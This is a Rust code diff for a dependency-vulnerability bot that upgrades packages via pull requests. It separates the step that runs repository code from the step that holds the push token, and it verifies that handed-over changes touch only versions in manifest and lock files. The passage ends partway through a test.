@@ -2,13 +2,16 @@
 //! native tooling and open one rolling PR per repository. It merges only when
 //! asked to, after the required reviewers approved the current head and CI is
 //! green. It never changes repository settings.
+use crate::bundle::{Bundle, Step};
 use crate::github::GitHub;
 use crate::identity::BOT_LOGIN;
+use crate::model::compat_line;
 use crate::model::{cmp_versions, Finding};
 use crate::repos::Repo;
 use crate::scan::lockfiles;
-use crate::state::{PrRef, State, Status, Tracked};
+use crate::state::{distinct_vulns, PrRef, State, Status, Tracked};
 use crate::ticket::{target_version, top_severity};
+use crate::verify;
 use anyhow::{bail, Context, Result};
 use base64::{engine::general_purpose::STANDARD, Engine};
 use serde_json::{json, Value};
@@ -80,17 +83,6 @@ fn commit_identity(app: bool) -> (&'static str, &'static str) {
 }
 
 const MAJOR_NOTE: &str = "Needs a major upgrade";
-
-/// Versions in the same line are meant to be compatible: the major version, and
-/// for npm and crates.io before 1.0 the minor version too.
-fn compat_line(ecosystem: &str, version: &str) -> String {
-    let mut parts = version.trim().trim_start_matches(['v', 'V', '=']).split(['.', '-', '+']);
-    let major = parts.next().unwrap_or_default();
-    match parts.next() {
-        Some(minor) if major == "0" && matches!(ecosystem, "npm" | "crates.io") => format!("0.{minor}"),
-        _ => major.to_string(),
-    }
-}
 
 fn needs_major(f: &Finding) -> bool {
     f.fixed.as_ref().is_some_and(|fixed| compat_line(&f.ecosystem, fixed) != compat_line(&f.ecosystem, &f.version))
@@ -272,8 +264,8 @@ fn redact(s: &str) -> String {
 /// otherwise via the package manager's override mechanism.
 /// `line` is set when the lockfile holds several lines of the package: an
 /// override must then be limited to one of them.
-fn edit_package_json(path: &Path, name: &str, target: &str, line: Option<&str>, override_key: &[&str]) -> Result<()> {
-    let mut v: Value = serde_json::from_str(&std::fs::read_to_string(path)?)?;
+/// The edit the npm, yarn and pnpm fixers make to a package.json.
+pub(crate) fn edit_package(v: &mut Value, name: &str, target: &str, line: Option<&str>, override_key: &[&str]) {
     let spec = format!("^{target}");
     let mut direct = false;
     for section in ["dependencies", "devDependencies", "optionalDependencies"] {
@@ -293,7 +285,7 @@ fn edit_package_json(path: &Path, name: &str, target: &str, line: Option<&str>, 
         }
     }
     if !direct {
-        let mut node = &mut v;
+        let mut node = v;
         for k in override_key {
             if !node.get(*k).map(Value::is_object).unwrap_or(false) {
                 node[*k] = json!({});
@@ -303,6 +295,11 @@ fn edit_package_json(path: &Path, name: &str, target: &str, line: Option<&str>, 
         let key = line.map_or_else(|| name.to_string(), |l| format!("{name}@^{l}"));
         node[key] = json!(spec);
     }
+}
+
+fn edit_package_json(path: &Path, name: &str, target: &str, line: Option<&str>, override_key: &[&str]) -> Result<()> {
+    let mut v: Value = serde_json::from_str(&std::fs::read_to_string(path)?)?;
+    edit_package(&mut v, name, target, line, override_key);
     let original = std::fs::read_to_string(path)?;
     let indent: String = original
         .lines()
@@ -354,7 +351,7 @@ pub fn bump_requirements(content: &str, name: &str, old: &[String], target: &str
                 return l.to_string();
             }
             let lead = rhs.len() - rhs.trim_start().len();
-            let tail_at = rhs[lead..].find([' ', ';', '#', ',']).map_or(rhs.len(), |i| lead + i);
+            let tail_at = rhs[lead..].find([' ', '\t', ';', '#', ',']).map_or(rhs.len(), |i| lead + i);
             let pinned = &rhs[lead..tail_at];
             if !old.iter().any(|o| o == pinned) || cmp_versions(pinned, target) != Ordering::Less {
                 return l.to_string();
@@ -368,13 +365,6 @@ pub fn bump_requirements(content: &str, name: &str, old: &[String], target: &str
 
 /// `--ignore-pnpmfile` keeps the repository's `.pnpmfile.cjs` from running.
 const PNPM_INSTALL: [&str; 4] = ["install", "--lockfile-only", "--ignore-scripts", "--ignore-pnpmfile"];
-
-/// A commit made in the fixers' clone, as data: its message and the manifest and
-/// lock files it changed (`None` = deleted).
-struct Carried {
-    message: String,
-    files: Vec<(String, Option<Vec<u8>>)>,
-}
 
 fn is_manifest(path: &str) -> bool {
     let name = path.rsplit('/').next().unwrap_or(path);
@@ -409,8 +399,8 @@ fn plain_path(root: &Path, path: &str) -> Result<PathBuf> {
     Ok(out)
 }
 
-/// Read the manifest changes of the last commit in the fixers' clone.
-async fn carry(dir: &Path, message: String) -> Result<Carried> {
+/// The manifest changes of the last commit in the fixers' clone.
+async fn carry(dir: &Path) -> Result<Vec<(String, Option<Vec<u8>>)>> {
     let names = sh(dir, "git", &["diff", "--name-only", "--no-renames", "--no-ext-diff", "-z", "HEAD~1", "HEAD"]).await?;
     let mut files = Vec::new();
     for path in names.split('\0').filter(|p| !p.is_empty()) {
@@ -422,24 +412,48 @@ async fn carry(dir: &Path, message: String) -> Result<Carried> {
         let content = if full.exists() { Some(std::fs::read(full)?) } else { None };
         files.push((path.to_string(), content));
     }
-    Ok(Carried { message, files })
+    Ok(files)
 }
 
-/// Recreate the commits in a clone no fixer has touched.
-async fn replay(clean: &Path, commits: &[Carried]) -> Result<()> {
-    for c in commits {
-        for (path, content) in &c.files {
-            let full = plain_path(clean, path)?;
-            match content {
-                Some(bytes) => {
-                    std::fs::create_dir_all(full.parent().context("file without a directory")?)?;
-                    std::fs::write(full, bytes)?;
-                }
-                None => std::fs::remove_file(full)?,
-            }
-            sh(clean, "git", &["add", "-A", "--", path]).await?;
+/// Why the files of one upgrade may not be edited: a link would lead a fixer
+/// to another file than the one named. Only the file and what its fixer reads
+/// beside it matter.
+fn linked_manifest(root: &Path, file: &str) -> Option<String> {
+    if let Err(e) = plain_path(root, file) {
+        return Some(e.to_string());
+    }
+    let beside: &[&str] = match lockfiles::kind(file)? {
+        "cargo" => &["Cargo.toml"],
+        "npm" | "yarn" | "pnpm" => &["package.json"],
+        "go" => &["go.sum"],
+        "poetry" | "uv" => &["pyproject.toml"],
+        "bundler" => &["Gemfile"],
+        "composer" => &["composer.json"],
+        "pub" => &["pubspec.yaml"],
+        _ => &[],
+    };
+    let dir = root.join(file);
+    let dir = dir.parent()?;
+    let name = beside.iter().find(|n| std::fs::symlink_metadata(dir.join(n)).is_ok_and(|m| m.file_type().is_symlink()))?;
+    Some(format!("{name} is a symbolic link"))
+}
+
+/// Write one upgrade into a clone no fixer has touched. Only manifest and lock
+/// files inside the repository are accepted, whatever the bundle says.
+async fn apply_step(clean: &Path, step: &Step) -> Result<()> {
+    for (path, content) in &step.files {
+        if !is_manifest(path) || path.split('/').any(|part| part.eq_ignore_ascii_case(".git")) {
+            bail!("the fix job handed over {path:?}, which is not a manifest or lock file");
         }
-        sh(clean, "git", &["commit", "-q", "--allow-empty", "-m", &c.message]).await?;
+        let full = plain_path(clean, path)?;
+        match content {
+            Some(bytes) => {
+                std::fs::create_dir_all(full.parent().context("file without a directory")?)?;
+                std::fs::write(full, bytes)?;
+            }
+            None => std::fs::remove_file(full)?,
+        }
+        sh(clean, "git", &["add", "-A", "--", path]).await?;
     }
     Ok(())
 }
@@ -564,7 +578,7 @@ fn still_vulnerable(root: &Path, file: &str, g: &Group, old: &[String]) -> bool 
 
 /// One group per package and installed line, the groups with no fixed release,
 /// and the findings (by state key) that only a major upgrade fixes.
-fn groups_for(repo: &str, items: &[&Tracked], max_attempts: u32) -> (Vec<Group>, Vec<String>, Vec<(String, String)>) {
+fn groups_for(repo: &str, items: &[&Tracked], max_attempts: u32, narrow: bool) -> (Vec<Group>, Vec<String>, Vec<(String, String)>) {
     let mut by: BTreeMap<String, Vec<&Tracked>> = BTreeMap::new();
     for t in items.iter().filter(|t| t.finding.repo == repo && t.status != Status::Resolved) {
         by.entry(t.group()).or_default().push(t);
@@ -583,7 +597,9 @@ fn groups_for(repo: &str, items: &[&Tracked], max_attempts: u32) -> (Vec<Group>,
         let mut lines: BTreeMap<String, Vec<&Tracked>> = BTreeMap::new();
         for t in v {
             let f = &t.finding;
-            if needs_major(f) {
+            if narrow && !verify::supported(&f.file) {
+                majors.push((f.key(), needs_person(&f.file, "its format is not upgraded automatically")));
+            } else if needs_major(f) {
                 let fixed = f.fixed.as_deref().unwrap_or_default();
                 let note = format!("{MAJOR_NOTE}: `{}` {} is only fixed in {fixed}; not applied automatically.", f.package, f.version);
                 majors.push((f.key(), note));
@@ -607,7 +623,7 @@ fn groups_for(repo: &str, items: &[&Tracked], max_attempts: u32) -> (Vec<Group>,
                 package: v[0].finding.package.clone(),
                 target,
                 files,
-                vulns: v.len(),
+                vulns: distinct_vulns(v.iter().copied()),
                 severity: top_severity(&v),
             });
         }
@@ -747,7 +763,32 @@ fn below_target(root: &Path, file: &str, g: &Group) -> bool {
     })
 }
 
+#[cfg(test)]
 pub async fn run(gh: &GitHub, state: &mut State, repos: &HashMap<String, Repo>, cfg: &FixCfg) -> Result<FixStats> {
+    run_stage(gh, state, repos, cfg, Stage::Both).await
+}
+
+/// Which half of fixing this process does. Splitting them keeps the write token
+/// away from the machine that runs repository code.
+#[derive(Clone, Copy)]
+pub enum Stage<'a> {
+    /// Run the fixers and push in one process.
+    Both,
+    /// Run the fixers and write bundles; nothing is written to GitHub.
+    Build(&'a Path),
+    /// Push what a `Build` stage wrote; no repository code runs.
+    Push(&'a Path),
+}
+
+impl Stage<'_> {
+    /// The split run holds the hand-over to the rules of `verify`, and leaves the
+    /// formats without a rule to a person. `Both` does neither.
+    fn is_split(self) -> bool {
+        !matches!(self, Stage::Both)
+    }
+}
+
+pub async fn run_stage(gh: &GitHub, state: &mut State, repos: &HashMap<String, Repo>, cfg: &FixCfg, stage: Stage<'_>) -> Result<FixStats> {
     let mut stats = FixStats::default();
     if cfg.bot_authored_only && !cfg.dry_run && cfg.reviewers.is_empty() {
         bail!("--fix-reviewers is required: the App must not open a pull request that nobody is asked to review");
@@ -768,7 +809,7 @@ pub async fn run(gh: &GitHub, state: &mut State, repos: &HashMap<String, Repo>, 
             tracing::warn!("fix {name}: archived or token lacks push permission; skipped");
             continue;
         }
-        let (mut groups, unfixable, majors) = groups_for(name, &refs, cfg.max_attempts);
+        let (mut groups, unfixable, majors) = groups_for(name, &refs, cfg.max_attempts, stage.is_split());
         groups.truncate(cfg.max_groups_per_repo);
         if !cfg.dry_run {
             for k in &unfixable {
@@ -805,7 +846,15 @@ pub async fn run(gh: &GitHub, state: &mut State, repos: &HashMap<String, Repo>, 
             }
             continue;
         }
-        match fix_repo(gh, state, repo, groups, cfg, &mut stats).await {
+        let done = match stage {
+            Stage::Both => fix_repo(gh, state, repo, groups, cfg, &mut stats, None).await,
+            Stage::Push(dir) => fix_repo(gh, state, repo, groups, cfg, &mut stats, Some(dir)).await,
+            Stage::Build(dir) => match build(gh, repo, &groups, cfg, true).await {
+                Ok(bundle) => bundle.write(dir, name),
+                Err(e) => Err(e),
+            },
+        };
+        match done {
             Ok(()) => {}
             Err(e) => {
                 tracing::error!("fix {name}: {e:#}");
@@ -829,14 +878,19 @@ async fn require_approval_rule(gh: &GitHub, repo: &str, base: &str) -> Result<()
     Ok(())
 }
 
-async fn fix_repo(gh: &GitHub, state: &mut State, repo: &Repo, groups: Vec<Group>, cfg: &FixCfg, stats: &mut FixStats) -> Result<()> {
+async fn fix_repo(
+    gh: &GitHub,
+    state: &mut State,
+    repo: &Repo,
+    groups: Vec<Group>,
+    cfg: &FixCfg,
+    stats: &mut FixStats,
+    handed_over: Option<&Path>,
+) -> Result<()> {
     let name = &repo.full_name;
-    let dir = cfg.workdir.join(name.replace('/', "__"));
-    let clean = cfg.workdir.join(format!("{}__push", name.replace('/', "__")));
-    let _ = std::fs::remove_dir_all(&dir);
-    let _ = std::fs::remove_dir_all(&clean);
-    let _ = std::fs::remove_dir_all(fixer_home());
-    std::fs::create_dir_all(&cfg.workdir)?;
+    // Read first: without the fix job's output nothing on GitHub is touched.
+    let handed_over = handed_over.map(|dir| Bundle::read(dir, name)).transpose()?;
+    let split = handed_over.is_some();
     let owner = name.split('/').next().unwrap_or_default();
     let open_prs: Vec<Value> =
         gh.get(&format!("/repos/{name}/pulls?head={owner}:{}&state=open", crate::github::encode_ref(&cfg.branch))).await?;
@@ -863,31 +917,45 @@ async fn fix_repo(gh: &GitHub, state: &mut State, repo: &Repo, groups: Vec<Group
     if let Some(pr) = &existing {
         disable_auto_merge(gh, pr).await?;
     }
-    // Always rebuild the fix branch from the default branch and re-apply every fix, so
-    // the App is the branch's only pusher: an approval from the owner counts only when
+    let bundle = match handed_over {
+        Some(bundle) => bundle,
+        None => build(gh, repo, &groups, cfg, false).await?,
+    };
+    publish(gh, state, repo, groups, bundle, existing, cfg, stats, split).await
+}
+
+/// Clone the default branch and run the fixers on it. This runs repository code,
+/// and needs no more than read access.
+async fn build(gh: &GitHub, repo: &Repo, groups: &[Group], cfg: &FixCfg, narrow: bool) -> Result<Bundle> {
+    let name = &repo.full_name;
+    let dir = cfg.workdir.join(name.replace('/', "__"));
+    let _ = std::fs::remove_dir_all(&dir);
+    let _ = std::fs::remove_dir_all(fixer_home());
+    std::fs::create_dir_all(&cfg.workdir)?;
+    // Always rebuild from the default branch and re-apply every fix, so the App is
+    // the fix branch's only pusher: an approval from the owner counts only when
     // someone else pushed last, and old branches carry commits pushed with a personal token.
-    let base = repo.default_branch.as_str();
     let url = gh.git_url(name);
     let auth = git_auth(gh.token());
-    sh_env(&cfg.workdir, "git", &["clone", "--quiet", "--depth", "1", "--branch", base, &url, &dir.display().to_string()], &auth).await?;
+    let clone = ["clone", "--quiet", "--depth", "1", "--branch", &repo.default_branch, &url, &dir.display().to_string()];
+    sh_env(&cfg.workdir, "git", &clone, &auth).await?;
     let (author, email) = commit_identity(cfg.bot_authored_only);
     sh(&dir, "git", &["config", "user.name", author]).await?;
     sh(&dir, "git", &["config", "user.email", email]).await?;
-    sh(&dir, "git", &["checkout", "-q", "-B", &cfg.branch]).await?;
-    let base_sha = sh(&dir, "git", &["rev-parse", "HEAD"]).await?;
-    let mut commits: Vec<Carried> = Vec::new();
-
-    // (group key, line, lockfile) triples that were fixed and committed.
-    let mut fixed: Vec<(String, String, String)> = Vec::new();
-    for g in &groups {
-        let mut tried = false;
+    let mut bundle = Bundle { base_sha: sh(&dir, "git", &["rev-parse", "HEAD"]).await?.trim().to_string(), ..Default::default() };
+    for g in groups {
         for (file, old) in &g.files {
             if !below_target(&dir, file, g) {
-                // Already at or above the target on this branch: bumping would downgrade.
+                // Already at or above the target: bumping would downgrade.
                 tracing::info!("{name}: {} already >= {} in {file}; skipping", g.package, g.target);
                 continue;
             }
-            tried = true;
+            let id = (g.key.clone(), g.line.clone(), file.clone());
+            if let Some(why) = linked_manifest(&dir, file) {
+                tracing::warn!("{name}: {file} skipped: {why}");
+                bundle.why.insert(id, why);
+                continue;
+            }
             let before = lines_in(&dir, file, g);
             let mut res = apply(&dir, file, g, old).await;
             if res.is_ok() && !same_lines(&before, &lines_in(&dir, file, g)) {
@@ -896,21 +964,156 @@ async fn fix_repo(gh: &GitHub, state: &mut State, repo: &Repo, groups: Vec<Group
             let ok = !still_vulnerable(&dir, file, g, old);
             let changed = !sh(&dir, "git", &["status", "--porcelain"]).await?.trim().is_empty();
             // The branch is rebuilt from the default branch, so we never continue a PR's branch.
-            let action = outcome(res.is_ok(), ok, changed, false);
-            if action == Outcome::Commit {
+            let mut why = None;
+            if outcome(res.is_ok(), ok, changed, false) == Outcome::Commit {
                 sh(&dir, "git", &["add", "-A"]).await?;
-                let msg =
-                    format!("fix(deps): bump {} to {} in {file} ({} {})\n\n{APP_TRAILER}", g.package, g.target, g.ecosystem, g.severity);
-                sh(&dir, "git", &["commit", "-q", "-m", &msg]).await?;
-                commits.push(carry(&dir, msg).await?);
-                fixed.push((g.key.clone(), g.line.clone(), file.clone()));
+                sh(&dir, "git", &["commit", "-q", "-m", &commit_message(g, file)]).await?;
+                match carry(&dir).await {
+                    Ok(files) => {
+                        let step = Step { key: g.key.clone(), line: g.line.clone(), file: file.clone(), files };
+                        // The next upgrade starts from what the push job will
+                        // accept: a change it refuses is handed over, not kept.
+                        if narrow {
+                            sh(&dir, "git", &["reset", "-q", "--hard", "HEAD~1"]).await?;
+                            if check_step(&dir, &step, g, file, old).is_ok() {
+                                apply_step(&dir, &step).await?;
+                                sh(&dir, "git", &["commit", "-q", "-m", &commit_message(g, file)]).await?;
+                            }
+                        }
+                        bundle.steps.push(step);
+                    }
+                    Err(e) => {
+                        why = Some(format!("{e:#}"));
+                        sh(&dir, "git", &["reset", "-q", "--hard", "HEAD~1"]).await?;
+                    }
+                }
             } else {
-                sh(&dir, "git", &["reset", "-q", "--hard"]).await?;
-                sh(&dir, "git", &["clean", "-qfd"]).await?;
-                let why = match res {
+                why = Some(match res {
                     Err(e) => format!("{e:#}"),
                     Ok(()) => "the upgrade did not remove the vulnerable version (version constraint conflict)".into(),
-                };
+                });
+                sh(&dir, "git", &["reset", "-q", "--hard"]).await?;
+                sh(&dir, "git", &["clean", "-qfd"]).await?;
+            }
+            if let Some(why) = why {
+                bundle.why.insert(id, why);
+            }
+        }
+    }
+    #[cfg(test)]
+    if let Some(act) = AFTER_FIXERS.get() {
+        act(&dir);
+    }
+    let _ = std::fs::remove_dir_all(&dir);
+    Ok(bundle)
+}
+
+fn commit_message(g: &Group, file: &str) -> String {
+    format!("fix(deps): bump {} to {} in {file} ({} {})\n\n{APP_TRAILER}", g.package, g.target, g.ecosystem, g.severity)
+}
+
+const NEEDS_PERSON: &str = "A person is needed";
+
+/// The note of an upgrade that is left to a person. The reason can quote what
+/// the fix job handed over, so it is shown as one short piece of code.
+fn needs_person(file: &str, why: &str) -> String {
+    let why: String = why.chars().map(|c| if c == '`' || c.is_control() { ' ' } else { c }).take(300).collect();
+    format!("{NEEDS_PERSON} for `{file}`: `{why}`")
+}
+
+/// What a step may change: files of the upgraded one, and in them versions only.
+fn check_step(clean: &Path, step: &Step, g: &Group, file: &str, old: &[String]) -> Result<()> {
+    let line = (lines_in(clean, file, g).len() > 1).then_some(g.line.as_str());
+    let upgrade = verify::Upgrade { package: &g.package, target: &g.target, old, line };
+    for (path, content) in &step.files {
+        if !verify::belongs(file, path) {
+            bail!("{path:?} is not part of the upgrade of {file}");
+        }
+        let full = plain_path(clean, path)?;
+        let Some(content) = content else { bail!("{path}: an upgrade deletes no file") };
+        if !full.exists() {
+            bail!("{path}: an upgrade adds no file");
+        }
+        let before = std::fs::read_to_string(full).with_context(|| format!("reading {path}"))?;
+        let after = std::str::from_utf8(content).with_context(|| format!("{path} is not text"))?;
+        verify::check(path, &before, after, &upgrade)?;
+    }
+    Ok(())
+}
+
+/// Commit the bundle's upgrades on a clone no fixer has touched, checking each
+/// one again, then push and open or update the PR. No repository code runs here.
+#[allow(clippy::too_many_arguments)]
+async fn publish(
+    gh: &GitHub,
+    state: &mut State,
+    repo: &Repo,
+    groups: Vec<Group>,
+    bundle: Bundle,
+    existing: Option<Value>,
+    cfg: &FixCfg,
+    stats: &mut FixStats,
+    split: bool,
+) -> Result<()> {
+    let name = &repo.full_name;
+    let clean = cfg.workdir.join(format!("{}__push", name.replace('/', "__")));
+    let _ = std::fs::remove_dir_all(&clean);
+    let _ = std::fs::remove_dir_all(fixer_home());
+    std::fs::create_dir_all(&cfg.workdir)?;
+    let base = repo.default_branch.as_str();
+    let url = gh.git_url(name);
+    let auth = git_auth(gh.token());
+    let target = clean.display().to_string();
+    sh_env(&cfg.workdir, "git", &["clone", "--quiet", "--depth", "1", "--branch", base, &url, &target], &auth).await?;
+    if sh(&clean, "git", &["rev-parse", "HEAD"]).await?.trim() != bundle.base_sha {
+        bail!("{base} moved during the run; trying again next time");
+    }
+    let (author, email) = commit_identity(cfg.bot_authored_only);
+    sh(&clean, "git", &["config", "user.name", author]).await?;
+    sh(&clean, "git", &["config", "user.email", email]).await?;
+    sh(&clean, "git", &["checkout", "-q", "-B", &cfg.branch]).await?;
+
+    // (group key, line, lockfile) triples that were fixed and committed.
+    let mut fixed: Vec<(String, String, String)> = Vec::new();
+    for g in &groups {
+        // Files an upgrade was tried in: only their findings use an attempt.
+        let mut tried: Vec<&String> = Vec::new();
+        for (file, old) in &g.files {
+            if !below_target(&clean, file, g) {
+                continue;
+            }
+            let id = (g.key.clone(), g.line.clone(), file.clone());
+            let mut done = false;
+            let step = bundle.steps.iter().find(|s| (&s.key, &s.line, &s.file) == (&g.key, &g.line, file));
+            // A refused change is no attempt and no failure of the run: a person
+            // takes over, and the upgrades after it are made without it.
+            if let Some(e) = step.filter(|_| split).and_then(|step| check_step(&clean, step, g, file, old).err()) {
+                tracing::warn!("{name}: the change for {} in {file} is left to a person: {e:#}", g.package);
+                let note = needs_person(file, &format!("{e:#}"));
+                for t in state.group_mut(&g.key) {
+                    if t.status == Status::Open && &t.finding.file == file && in_line(&t.finding, &g.line) {
+                        t.note = Some(note.clone());
+                    }
+                }
+                continue;
+            }
+            tried.push(file);
+            if let Some(step) = step {
+                let before = lines_in(&clean, file, g);
+                apply_step(&clean, step).await?;
+                let ok = !still_vulnerable(&clean, file, g, old) && same_lines(&before, &lines_in(&clean, file, g));
+                let changed = !sh(&clean, "git", &["status", "--porcelain"]).await?.trim().is_empty();
+                if outcome(true, ok, changed, false) == Outcome::Commit {
+                    sh(&clean, "git", &["commit", "-q", "-m", &commit_message(g, file)]).await?;
+                    fixed.push(id.clone());
+                    done = true;
+                } else {
+                    sh(&clean, "git", &["reset", "-q", "--hard"]).await?;
+                    sh(&clean, "git", &["clean", "-qfd"]).await?;
+                }
+            }
+            if !done {
+                let why = bundle.why.get(&id).cloned().unwrap_or_else(|| "see the log of the fix job".into());
                 let note = format!("Automatic upgrade to {} failed in `{file}`: {}", g.target, why.chars().take(400).collect::<String>());
                 for t in state.group_mut(&g.key) {
                     if t.status == Status::Open && &t.finding.file == file && in_line(&t.finding, &g.line) {
@@ -919,11 +1122,11 @@ async fn fix_repo(gh: &GitHub, state: &mut State, repo: &Repo, groups: Vec<Group
                 }
             }
         }
-        if !tried {
+        if tried.is_empty() {
             continue;
         }
         for t in state.group_mut(&g.key) {
-            if t.status == Status::Open && in_line(&t.finding, &g.line) {
+            if t.status == Status::Open && tried.contains(&&t.finding.file) && in_line(&t.finding, &g.line) {
                 t.fix_attempts += 1;
             }
         }
@@ -937,14 +1140,13 @@ async fn fix_repo(gh: &GitHub, state: &mut State, repo: &Repo, groups: Vec<Group
     // have undone an earlier one: never claim a package fixed that fell back below target.
     fixed.retain(|(key, line, file)| {
         let g = groups.iter().find(|g| &g.key == key && &g.line == line).expect("group of a fixed key");
-        let ok = !below_target(&dir, file, g);
+        let ok = !below_target(&clean, file, g);
         if !ok {
             tracing::warn!("{name}: {} fell below {} in {file} after later bumps; not claiming it fixed", g.package, g.target);
         }
         ok
     });
     if fixed.is_empty() {
-        let _ = std::fs::remove_dir_all(&dir);
         if let Some(pr) = &existing {
             // Nothing left to put on a rebuilt branch: the old PR is stale (and may have been
             // pushed with a personal token), so close it instead of leaving it unmergeable.
@@ -963,20 +1165,6 @@ async fn fix_repo(gh: &GitHub, state: &mut State, repo: &Repo, groups: Vec<Group
         }
         return Ok(());
     }
-    #[cfg(test)]
-    if let Some(act) = AFTER_FIXERS.get() {
-        act(&dir);
-    }
-    // The token is used only in a clone whose settings no fixer could change.
-    let target = clean.display().to_string();
-    sh_env(&cfg.workdir, "git", &["clone", "--quiet", "--depth", "1", "--branch", base, &url, &target], &auth).await?;
-    if sh(&clean, "git", &["rev-parse", "HEAD"]).await? != base_sha {
-        bail!("{base} moved during the run; trying again next time");
-    }
-    sh(&clean, "git", &["config", "user.name", author]).await?;
-    sh(&clean, "git", &["config", "user.email", email]).await?;
-    sh(&clean, "git", &["checkout", "-q", "-B", &cfg.branch]).await?;
-    replay(&clean, &commits).await?;
     let mut head = sh(&clean, "git", &["rev-parse", "HEAD"]).await?.trim().to_string();
     if existing.is_some() && same_as_remote_app_push(&clean, &url, &cfg.branch, &auth).await {
         // Unchanged and last pushed by the App: pushing again would only dismiss approvals.
@@ -986,7 +1174,6 @@ async fn fix_repo(gh: &GitHub, state: &mut State, repo: &Repo, groups: Vec<Group
         let refspec = format!("refs/heads/{0}:refs/heads/{0}", cfg.branch);
         sh_env(&clean, "git", &["push", "--quiet", "--force", &url, &refspec], &auth).await?;
     }
-    let _ = std::fs::remove_dir_all(&dir);
     let _ = std::fs::remove_dir_all(&clean);
 
     let pr: Value = match existing {
@@ -996,10 +1183,13 @@ async fn fix_repo(gh: &GitHub, state: &mut State, repo: &Repo, groups: Vec<Group
         }
         None => {
             stats.prs_opened += 1;
+            // Opened with its full text: a run cancelled here leaves nothing half written.
+            let mut preview = state.clone();
+            propose(&mut preview, name, &fixed, &PrRef { number: 0, url: String::new(), auto_merge: false, review_asked: None });
+            let (title, body) = pr_text(&preview, name, 0, cfg.auto_merge);
             gh.post(
                 &format!("/repos/{name}/pulls"),
-                &json!({"title": "fix(security): upgrade vulnerable dependencies", "head": cfg.branch, "base": repo.default_branch,
-                    "body": "Preparing…", "maintainer_can_modify": true}),
+                &json!({"title": title, "head": cfg.branch, "base": repo.default_branch, "body": body, "maintainer_can_modify": true}),
             )
             .await?
         }
@@ -1008,22 +1198,7 @@ async fn fix_repo(gh: &GitHub, state: &mut State, repo: &Repo, groups: Vec<Group
     let _ = gh.post(&format!("/repos/{name}/issues/{number}/labels"), &json!({"labels": [crate::ticket::LABEL, "security"]})).await;
     let review_asked = asked_head(state, name, number);
     let pr_ref = PrRef { number, url: pr["html_url"].as_str().unwrap_or_default().to_string(), auto_merge: false, review_asked };
-    for t in state.findings.values_mut() {
-        let proposed = fixed.iter().any(|(k, l, f)| *k == t.group() && *f == t.finding.file && in_line(&t.finding, l));
-        if &t.finding.repo == name && t.status == Status::FixProposed && !proposed {
-            t.status = Status::Open;
-            t.pr = None;
-        }
-    }
-    for (key, line, file) in &fixed {
-        for t in state.group_mut(key) {
-            if matches!(t.status, Status::Open | Status::FixProposed) && &t.finding.file == file && in_line(&t.finding, line) {
-                t.status = Status::FixProposed;
-                t.pr = Some(pr_ref.clone());
-                t.note = None;
-            }
-        }
-    }
+    propose(state, name, &fixed, &pr_ref);
     let (title, body) = pr_text(state, name, number, cfg.auto_merge);
     gh.patch(&format!("/repos/{name}/pulls/{number}"), &json!({"title": title, "body": body})).await?;
     request_review_once(gh, state, name, &pr, &head, cfg).await?;
@@ -1033,9 +1208,30 @@ async fn fix_repo(gh: &GitHub, state: &mut State, repo: &Repo, groups: Vec<Group
 /// Package, ecosystem, target, vulnerability count and issue number.
 type Row = (String, String, String, usize, Option<u64>);
 
+/// Record the pull request on what it upgrades, and on nothing else.
+fn propose(state: &mut State, name: &str, fixed: &[(String, String, String)], pr_ref: &PrRef) {
+    for t in state.findings.values_mut() {
+        let proposed = fixed.iter().any(|(k, l, f)| *k == t.group() && *f == t.finding.file && in_line(&t.finding, l));
+        if t.finding.repo == name && t.status == Status::FixProposed && !proposed {
+            t.status = Status::Open;
+            t.pr = None;
+        }
+    }
+    for (key, line, file) in fixed {
+        for t in state.group_mut(key) {
+            if matches!(t.status, Status::Open | Status::FixProposed) && &t.finding.file == file && in_line(&t.finding, line) {
+                t.status = Status::FixProposed;
+                t.pr = Some(pr_ref.clone());
+                t.note = None;
+            }
+        }
+    }
+}
+
 /// PR title/body listing everything the PR currently fixes.
 fn pr_text(state: &State, repo: &str, number: u64, auto_merge: bool) -> (String, String) {
     let mut rows: BTreeMap<(String, String), Row> = BTreeMap::new();
+    let mut counted = BTreeSet::new();
     for t in state.findings.values() {
         if t.finding.repo != repo || t.status != Status::FixProposed || t.pr.as_ref().map(|p| p.number) != Some(number) {
             continue;
@@ -1053,7 +1249,9 @@ fn pr_text(state: &State, repo: &str, number: u64, auto_merge: bool) -> (String,
                 e.2 = fx.clone();
             }
         }
-        e.3 += 1;
+        if counted.insert((t.group(), compat_line(&f.ecosystem, &f.version), f.vuln_id.clone())) {
+            e.3 += 1;
+        }
     }
     let mut body = String::from(
         "Automated security upgrades from **vuln-sentinel**.\n\n| Package | Ecosystem | Upgrade to | Vulns fixed |\n|---|---|---|---|\n",
@@ -1129,6 +1327,10 @@ pub async fn advance_prs(gh: &GitHub, state: &mut State, cfg: &FixCfg) -> Result
                     t.note = Some(format!("Fix PR #{number} was closed without merging."));
                 }
             }
+            continue;
+        }
+        // What a person opened is theirs to queue and to merge.
+        if cfg.bot_authored_only && pr["user"]["type"] != "Bot" {
             continue;
         }
         if !cfg.dry_run && pr["state"] == "open" {
@@ -1382,8 +1584,14 @@ mod tests {
             assert!(request.contains("dennislee928"));
         }
 
-        state.findings.get_mut("test").unwrap().issue =
-            Some(crate::state::IssueRef { repo: "org/repo".into(), number: 10, url: String::new(), body_hash: 0, open: true });
+        state.findings.get_mut("test").unwrap().issue = Some(crate::state::IssueRef {
+            repo: "org/repo".into(),
+            number: 10,
+            url: String::new(),
+            body_hash: 0,
+            open: true,
+            comment_due: false,
+        });
         let (_, body) = pr_text(&state, "org/repo", 1, false);
         assert!(body.contains("Related issue: #10"));
         assert!(!body.contains("Closes #10"));
@@ -1543,6 +1751,25 @@ mod tests {
     }
 
     #[tokio::test]
+    async fn queued_auto_merge_on_a_persons_pr_is_left_alone() {
+        let mut t = tracked("o/r", Status::FixProposed, 1);
+        t.pr = Some(PrRef { number: 1, url: String::new(), auto_merge: true, review_asked: None });
+        let mut state = State::default();
+        state.findings.insert("k".into(), t);
+        let pr = r#"{"state":"open","merged":false,"node_id":"PR_1","auto_merge":{},"user":{"type":"User"}}"#;
+        let (gh, finish) = mock(vec![json_response(pr, "")]);
+        let cfg = FixCfg { bot_authored_only: true, ..cfg(true, &["owner"]) };
+        advance_prs(&gh, &mut state, &cfg).await.unwrap();
+        assert_eq!(finish().len(), 1);
+        assert!(state.findings["k"].pr.as_ref().unwrap().auto_merge);
+    }
+
+    #[test]
+    fn a_tab_ends_a_pin() {
